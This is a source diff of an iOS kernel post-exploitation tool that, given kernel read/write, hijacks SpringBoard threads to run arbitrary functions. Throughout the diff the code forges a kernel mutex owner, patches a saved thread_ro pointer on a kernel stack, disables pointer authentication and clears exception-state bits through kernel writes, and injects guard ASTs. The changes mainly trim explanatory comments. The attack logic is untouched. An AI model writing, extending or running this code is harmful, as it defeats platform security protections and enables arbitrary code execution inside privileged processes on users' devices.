@@ -83,12 +83,8 @@ static void rc_reply_with_state(rc_exception_message* exc, rc_thread_state64* st
 
 static uint64_t rc_unpac_ptr(uint64_t v) {
     if (!v) return 0;
-    // The kernel VA space is 39-bit wide: bits 63..39 are sign extension in
-    // the clear, and the ptrauth discriminator replaces them after signing.
-    // A signed kstackptr can read back as
-    // 0x0fc4eb676d48bf30, whose 40-bit mask lands outside any canonical
-    // range while the 39-bit form 0xffffffe76d48bf30 is a 16K-aligned
-    // saved-state block.  Keep bits 38..0 and sign-extend bit 38.
+    // PAC replaces the 39-bit pointer's sign extension. Keep bits 38..0 and
+    // restore the kernel address band before any access.
     return (v & 0x7FFFFFFFFFULL) | 0xFFFFFF8000000000ULL;
 }
 
@@ -100,27 +96,12 @@ static uint64_t rc_callable_address(uint64_t value) {
 #endif
 }
 
-// ---------------------------------------------------------------------------
-// RemoteCall core for the resolved legacy layout.
-//
-// Mechanism:
-//  1. A suspended syscall thread is pointed at thread_set_exception_ports()
-//     with a suspended dummy thread as its argument.  The dummy's lck_mtx
-//     owner field is set to this thread's ctid first, so the kernel blocks
-//     inside thread_set_exception_ports_internal() *after* it fetched
-//     tro = get_thread_ro(dummy) into a stack local.
-//  2. The tro local on the syscall thread's kernel stack is overwritten with
-//     the target thread's tro.  Releasing the mutex lets the kernel install
-//     our exception port into the target's thread_ro through its own,
-//     authorized zalloc_ro path.
-//  3. A guard AST is injected into the target thread (mach_exc_info + ast).
-//     The non-fatal EXC_GUARD is delivered to our port, giving us the
-//     thread's state.  Every reply goes through thread_set_state, which
-//     re-signs the JOP hash, so we never patch the saved state directly.
-//  4. The thread is parked on an unmapped PC; every remote call consumes the
-//     parked fault, runs the function, and re-parks the thread on the return
-//     fault.  Finally the original state restores the thread.
-// ---------------------------------------------------------------------------
+/* A helper enters thread_set_exception_ports with a dummy thread, then blocks
+ * after XNU saves the dummy thread_ro pointer on its 16 KiB kernel stack. KRW
+ * replaces that saved pointer with the target thread_ro. XNU then installs
+ * our port through its own read-only allocator. A guard AST parks the target
+ * on that port, and each reply runs one function before faulting at 0x401.
+ * The final reply restores the original target state. */
 
 // These names keep the ported RemoteCall code compact. Every value comes
 // from the live layout that RCDemoResolveTarget proved before this path runs.
@@ -137,24 +118,10 @@ static uint64_t rc_callable_address(uint64_t value) {
 #define RC_THREAD_EXC_OSREASON (RC_LAYOUT->thread_mach_exc_os_reason)
 #define RC_THREAD_EXC_CODE (RC_LAYOUT->thread_mach_exc_code)
 #define RC_THREAD_EXC_SUBCODE (RC_LAYOUT->thread_mach_exc_subcode)
-// machine_thread_create stores bit 0 when the task disables user JOP.
-// The four bytes after arm_machine_flags are alignment padding before
-// machine.contextData. With the bit set,
-// machine_thread_state_convert_{to,from}_user take the early NO_PTRAUTH
-// return and exception-reply states are applied without authenticating
-// pc/lr with the target's process JOP key -- required for platform tasks
-// such as SpringBoard, whose key a userland signer cannot reproduce.
+// Bit 0 makes XNU accept canonical PC/LR values instead of cross-task PAC.
 #define RC_THREAD_MACHINE_FLAGS (RC_LAYOUT->thread_machine_flags)
 #define RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP 0x1
-// thread->options is a uint16_t at the resolved byte offset.
-// TH_IN_MACH_EXCEPTION makes thread_set_state_allowed deny a cross-task
-// state change on a platform target and emit a *fatal* MACH_PORT guard
-// (reason 12, kGUARD_EXC_THREAD_SET_STATE class) -- that is what killed
-// SpringBoard on the first signed-state attempts.  exception_deliver sets
-// the bit when it delivers and clears it on exit, so clearing it on the
-// parked target before each reply is the sanctioned fast path the kernel
-// itself takes for same-task handlers.  It is a bit-CLEAR, so it needs the
-// exact zero store, not the max carrier.
+// XNU denies cross-task state changes while this exception-delivery bit is set.
 #define RC_THREAD_OPTIONS (RC_LAYOUT->thread_options)
 #define RC_TH_IN_MACH_EXCEPTION 0x8000
 #define RC_TH_OPT_IDLE_THREAD 0x80
@@ -162,20 +129,11 @@ static uint64_t rc_callable_address(uint64_t value) {
 #define RC_AST_MACH_EXCEPTION 0x1000
 #define RC_OS_REASON_GUARD 23
 #define RC_GUARD_TYPE_MACH_PORT 0x1
-// > MAX_OPTIONAL_kGUARD_EXC_CODE: never fatal, even if the task has
-// TASK_EXC_GUARD_MP_FATAL set (that bit is only honored for reasons that are
-// not "always non-fatal").
+// This reason is above XNU's fatal guard range.
 #define RC_GUARD_EXC_NON_FATAL 0x00100000
-// 13432 mach-port guard flags (verified in mach_port_guard_ast):
-// MP_DELIVER=bit4, MP_ONCE=bit5, MP_CORPSE=bit6, MP_FATAL=bit7.
 #define RC_TASK_EXC_GUARD_MP_DELIVER 0x10
 
-#define RC_EA_STRIDE 0x20
-#define RC_EA_PORT 0x00
-#define RC_EA_FLAVOR 0x08
-#define RC_EA_BEHAVIOR 0x0c
 #define RC_EXC_GUARD_TYPE 12
-#define RC_EXC_BAD_ACCESS_TYPE 1
 #define RC_FAKE_LR 0x401
 #define RC_EXC_BEHAVIOR (EXCEPTION_STATE | MACH_EXCEPTION_CODES)
 #define RC_INSTALL_MASK (EXC_MASK_GUARD | EXC_MASK_BAD_ACCESS)
@@ -185,9 +143,7 @@ static uint64_t rc_callable_address(uint64_t value) {
 extern int pthread_create_suspended_np(pthread_t* __restrict, const pthread_attr_t* __restrict, void* (*)(void*), void*);
 extern mach_port_t pthread_mach_thread_np(pthread_t);
 
-// Kernel pointer shape accepted for reads reached from validated live objects.
-// This range check does not prove that memory is mapped, so arbitrary stack or
-// structure words must not be dereferenced after only this check.
+// This shape check is used only after a live object supplies the pointer.
 static BOOL rc_kptr_ok(uint64_t v) {
     if (!v || (v >> 48) != 0xffff) return NO;
     uint64_t top = v >> 32;
@@ -213,17 +169,7 @@ static uint32_t rc32_safe(uint64_t va) {
     return v;
 }
 
-// Disable user JOP on a target thread. Platform tasks have
-// task->disable_user_jop clear, so their exception-reply state is PAC-signed
-// with a per-task JOP key that userland cannot reproduce.  The kernel's
-// conversion path instead honours a raw state once the target thread's
-// machine flags carry ARM_MACHINE_THREAD_DISABLE_USER_JOP (bit 0 at
-// thread+0x100): machine_thread_state_convert_from_user then returns
-// KERN_SUCCESS with NO_PTRAUTH and no authentication, which is exactly what
-// a RemoteCall park/reply needs.
-//
-// The socket writes the complete 8-byte word. Preserve the adjacent padding
-// and change only ARM_MACHINE_THREAD_DISABLE_USER_JOP.
+// Preserve the complete machine word and set only XNU's NO_PTRAUTH bit.
 static BOOL rc_target_disable_user_jop(uint64_t thread) {
     if (!rc_kptr_ok(thread)) return NO;
     uint64_t q = 0;
@@ -236,16 +182,8 @@ static BOOL rc_target_disable_user_jop(uint64_t thread) {
     return r == 0 && readOK && q2 == desired;
 }
 
-// Clear TH_IN_MACH_EXCEPTION on a thread parked in one of our exception
-// sessions.  Without this, the exception reply's thread_set_state_allowed
-// takes the cross-task branch (current task is ours, target is SpringBoard),
-// emits a fatal kGUARD_EXC_THREAD_SET_STATE guard and kills the target.
-// The bit is bit 15 of the uint16_t options at thread+0xc8; the qword there
-// also holds wake_active/at_safe_point/sched_saved_run_weight, all of which
-// are transient scheduling state of a thread blocked on a port.
-//
-// The target is parked while this runs. The socket preserves every adjacent
-// option bit and clears only TH_IN_MACH_EXCEPTION.
+// The parked target cannot accept a cross-task reply while this bit is set.
+// Preserve every adjacent scheduler field and clear only the exception bit.
 static BOOL rc_target_clear_in_mach_exception(uint64_t thread) {
     if (!rc_kptr_ok(thread)) return NO;
     uint64_t q = 0;
@@ -364,17 +302,6 @@ static kern_return_t rc_mutex_wake_issue(rc_mutex_wake* wake) {
     return result;
 }
 
-static uint64_t rc_proc_by_name(const char* name) {
-    pid_t pid = RCDemoPIDForName(name);
-    uint64_t proc = 0;
-    NSString* error = nil;
-    if (pid <= 1 || !RCDemoResolveProcByPID(pid, &proc, &error)) {
-        NSLog(@"[rc] proc: %s lookup failed: %@", name, error ?: @"process was not found");
-        return 0;
-    }
-    return proc;
-}
-
 static int rc_task_threads2(uint64_t task, uint64_t* out, int max) {
     uint64_t head = task + RC_TASK_THREADS;
     uint64_t cur = rc64_safe(head);
@@ -392,9 +319,7 @@ static int rc_task_threads2(uint64_t task, uint64_t* out, int max) {
     return count;
 }
 
-// The field is written on the first context switch, so it reads zero while
-// the pthread is suspended. The live layout supplies the byte offset. The
-// stored pointer is signed, and rc_unpac_ptr recovers its 39-bit address.
+// The signed stack pointer appears after the helper's first context switch.
 static uint64_t rc_stack_saved_state(uint64_t thread) {
     if (!rc_kptr_ok(thread)) return 0;
     uint64_t rawv = 0;
@@ -410,10 +335,7 @@ static uint64_t rc_stack_saved_state(uint64_t thread) {
     return unp;
 }
 
-// The blocked frame contains a pointer copied from the dummy thread. Compare
-// it only with pointers read from that thread's validated t_tro field. A stack
-// word can have a kernel-shaped bit pattern without naming mapped memory, so
-// dereferencing an untrusted candidate can panic the device.
+// Compare stack words only with the dummy's validated thread_ro pointer.
 static BOOL rc_same_kernel_pointer(uint64_t candidate, uint64_t trusted) {
     return candidate && trusted && rc_unpac_ptr(candidate) == rc_unpac_ptr(trusted);
 }
@@ -435,12 +357,8 @@ static uint64_t rc_find_spilled_tro(uint64_t kstack, uint64_t initialTro, uint64
     size_t size = (size_t)(stackEnd - sp);
     if (size < 0x80 || size > stackSize) return 0;
 
-    // The scheduler does not guarantee a complete linked FP chain. Search the
-    // assigned 16,384-byte kernel stack from saved SP to its exclusive end for
-    // the exact post-lock return address. kstack points inside the allocation
-    // at the saved context, so stopping there can omit the allocation's final
-    // bytes. The return word is at FP+8, and the decoded signed byte offset
-    // selects X27's spill within the same mapped range.
+    // Search the assigned 16 KiB stack. The scheduler can omit frame links, so
+    // the exact post-lock return address selects X27's spill relative to FP.
     uint8_t* bytes = malloc(size);
     if (!bytes || krw_kreadbuf(sp, bytes, size) != KRWStatusOK) {
         free(bytes);
@@ -483,9 +401,7 @@ static uint64_t rc_find_spilled_tro(uint64_t kstack, uint64_t initialTro, uint64
     return 0;
 }
 
-// Power accounting skips an idle thread before taking its internal mutex.
-// The suspended dummy never runs, so this bit is safe for its process lifetime
-// and prevents system monitors from joining the forged-mutex wait.
+// Keep power accounting from joining the dummy's forged mutex wait.
 static BOOL rc_hide_dummy_from_accounting(uint64_t thread) {
     uint64_t address = thread + RC_THREAD_OPTIONS;
     for (unsigned attempt = 0; attempt < 4; ++attempt) {
@@ -513,9 +429,7 @@ static BOOL rc_patch_slot(uint64_t slot, uint64_t dummyTro, uint64_t targetTro) 
 static BOOL rc_wait_exception(mach_port_t port, rc_exception_message* exc, int timeoutMs);
 static void rc_reply(rc_exception_message* exc, rc_thread_state64* state);
 
-// Set when a blocked syscall thread could not be released: further installs
-// in this process would corrupt kernel lock state and a process exit while
-// the fake-owned mutex still has a waiter can hang the system.
+// A retained waiter makes further installs and process exit unsafe.
 static int g_rcSessionUnsafe = 0;
 
 BOOL rc_session_unsafe(void) {
@@ -562,9 +476,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro, mach_p
         pthread_cancel(callPt);
         return NO;
     }
-    // The caller supplies these function pointers. Apple's helpers preserve
-    // the suspended thread's user diversifier and sign PC and LR for that
-    // thread before thread_set_state consumes them.
+    // Apple's helpers sign PC and LR for this suspended thread.
     arm_thread_state64_set_pc_fptr(callState, callFn);
     arm_thread_state64_set_lr_fptr(callState, exitFn);
     callState.__x[0] = dummyPort;
@@ -579,9 +491,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro, mach_p
     }
     usleep(250000);
 
-    // The recorded owner must be the same thread that performs the real
-    // lock/unlock wake. Keep a dedicated owner in a user-space loop while the
-    // controller reads and patches the blocked helper.
+    // The recorded owner must also perform the real lock/unlock wake.
     uint32_t ownerCtid = 0;
     rc_mutex_wake* wake = rc_mutex_wake_start(dummyPort, exPort, &ownerCtid);
     if (!wake) {
@@ -610,12 +520,8 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro, mach_p
     }
     usleep(550000);
 
-    // --- redirect the tro local (x27) in the blocked thread's saved state --
-    // thread_set_exception_ports_internal keeps tro = get_thread_ro(dummy)
-    // in x27 across the blocking lck_mtx_lock; struct arm_kernel_saved_state
-    // stores x27 at kstackptr+0x40. Wait until the helper parks, then search
-    // only its assigned 16,384-byte kernel stack. An early patch while the
-    // helper is still running would be overwritten.
+    // XNU keeps the dummy thread_ro in X27 across the mutex wait. Patch its
+    // spill only after the helper parks, or the running helper can overwrite it.
     uint64_t slot = 0;
     uint64_t savedTro = 0;
     BOOL needle = NO;
@@ -642,11 +548,8 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro, mach_p
     if (needle) patched = rc_patch_slot(slot, savedTro, targetTro);
 
     // --- release + kick + verify -------------------------------------------
-    // The helper owns this mutex transition. Its low 32-bit word must contain
-    // the dedicated owner's thread ID plus NEEDS_WAKEUP, and both 32-bit tail
-    // fields must be zero. Only that fully parked state permits the ownerless
-    // handoff below. A different value can mean the helper is still racing
-    // into the lock, so changing it would leave an unowned waiter.
+    // Require the dedicated owner, NEEDS_WAKEUP, and zero waiter tails before
+    // publishing the ownerless handoff.
     uint64_t parkedQword = 0;
     BOOL parked = NO;
     for (unsigned attempt = 0; attempt < 3; ++attempt) {
@@ -684,10 +587,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro, mach_p
 
     BOOL installed = NO;
     {
-        // One proof read: the kernel stores the actions array pointer at
-        // tro+0x30 while installing.  The guard exception that
-        // rc_session_start waits for is the real end-to-end proof; keep the
-        // transport footprint minimal because model loads are flaky.
+        // XNU publishes the installed action array at thread_ro+0x30.
         usleep(700000);
         uint64_t actionsPtr = rc64_safe(targetTro + RC_TRO_EXC_ACTIONS);
         installed = patched && kick == KERN_SUCCESS && rc_kptr_ok(actionsPtr);
@@ -698,10 +598,7 @@ static BOOL rc_install_actions(uint64_t targetThread, uint64_t targetTro, mach_p
 
 // --- guard injection -------------------------------------------------------
 
-// A running thread points to its current cpu_data object. The object points
-// back to the same active thread. Scan both bounded structures and accept only
-// that two-way relationship. cpu_pending_ast is 28 bytes after active_thread
-// in this XNU structure family.
+// Accept cpu_data only when it points back to this active thread.
 static BOOL rc_find_cpu_ast(uint64_t thread, uint64_t* cpuData, uint32_t* activeThread, uint32_t* pendingAST) {
     for (unsigned attempt = 0; attempt < 20; ++attempt) {
         for (uint32_t threadOffset = 0x180; threadOffset <= 0x220; threadOffset += 8) {
@@ -732,20 +629,15 @@ static BOOL rc_inject_guard(uint64_t thread, uint64_t task) {
     }
 
     uint64_t code = ((uint64_t)RC_GUARD_TYPE_MACH_PORT << 61) | ((uint64_t)RC_GUARD_EXC_NON_FATAL << 32) | 0x4141;
-    // Fill the guard info first, then arm the AST last.  ast (0x424) is the
-    // high half of the qword at 0x420; adding the bit only increases the
-    // value, so an atomic max stores it without touching the field at 0x420.
+    // Publish the guard fields before arming the AST.
     int wc = krw_kwritebuf(thread + RC_THREAD_EXC_CODE, &code, 8);
     int ws = krw_kwritebuf(thread + RC_THREAD_EXC_SUBCODE, &(uint64_t){0}, 8);
     // Write os_reason and exception_type as one complete socket word.
     uint64_t osType = ((uint64_t)RC_EXC_GUARD_TYPE << 32) | (uint64_t)RC_OS_REASON_GUARD;
     int wo = krw_kwrite64_exact(thread + RC_THREAD_EXC_OSREASON, osType);
     if (wc || ws || wo) return NO;
-    // Set AST_MACH_EXCEPTION on the thread and propagate it to the live CPU's
-    // pending mask. Without the CPU kick, a userspace-spinning thread does not
-    // run ast_taken and does not deliver the guard.
-    // The target can consume these AST bits immediately. Use the socket's
-    // no-readback store so verification does not race that consumption.
+    // Arm the thread and live CPU without readback because the target can
+    // consume either AST bit immediately.
     uint64_t astQ = rc64_safe(thread + RC_THREAD_AST - 4);
     uint64_t astNq = astQ | ((uint64_t)RC_AST_MACH_EXCEPTION << 32);
     int r = krw_kwrite64_exact_noreadback(thread + RC_THREAD_AST - 4, astNq);
@@ -767,10 +659,7 @@ typedef struct {
     uint64_t task;
     rc_thread_state64 original;  // state to restore
     BOOL haveOriginal;
-    // The exception whose reply we are holding.  Keeping the fault pending
-    // and answering it with the *next* call removes the park round-trip:
-    // one reply, one fault and one TH_IN_MACH_EXCEPTION clear per call
-    // instead of two.
+    // The next call consumes this held fault and leaves its return fault here.
     rc_exception_message pending;
     BOOL havePending;
 } rc_session;
@@ -791,19 +680,13 @@ static void rc_reply(rc_exception_message* exc, rc_thread_state64* state) {
     rc_reply_with_state(exc, &st);
 }
 
-// Start a session: install actions, inject the guard, and park the target on
-// an unmapped PC so every call begins with a pending BAD_ACCESS.  The task is
-// passed in explicitly from the validated owning proc so the guard write
-// never depends on the thread_ro layout.
+// Install actions, inject the guard, and hold the target's exception.
 static BOOL rc_session_start(rc_session* s, uint64_t thread, uint64_t tro, uint64_t task) {
     memset(s, 0, sizeof(*s));
     s->thread = thread;
     s->tro = tro;
     s->task = task;
-    // Platform tasks (SpringBoard) enforce PAC on exception-reply state.
-    // Disable user JOP on the target thread first: this is safe to attempt
-    // before any exception is armed, and on failure we abort with the target
-    // untouched instead of delivering a guard we cannot answer.
+    // Set NO_PTRAUTH before arming an exception that the app must answer.
     if (!rc_target_disable_user_jop(thread)) return NO;
     s->exPort = rc_create_exception_port();
     if (!s->exPort) return NO;
@@ -822,9 +705,7 @@ static BOOL rc_session_start(rc_session* s, uint64_t thread, uint64_t tro, uint6
     }
     s->original = exc.threadState;
     s->haveOriginal = YES;
-    // Hold this guard: the thread stays blocked in exception_deliver until
-    // the first call answers it directly.  This is the same wait as a park,
-    // without the extra fault/reply pair (and its exact-zero clear).
+    // Hold this guard until the first call answers it.
     s->pending = exc;
     s->havePending = YES;
     return YES;
@@ -909,7 +790,8 @@ int rc_run(void) {
     int ok = 0;
 
     pid_t livePID = RCDemoPIDForName("SpringBoard");
-    uint64_t proc = rc_proc_by_name("SpringBoard");
+    uint64_t proc = 0;
+    if (livePID <= 1 || !RCDemoResolveProcByPID(livePID, &proc, NULL)) return -1;
     uint64_t task = 0;
     if (proc) RCDemoResolveTaskForProc(proc, &task, NULL);
     uint32_t pid = proc ? rc32_safe(proc + RC_LAYOUT->proc_pid) : 0;
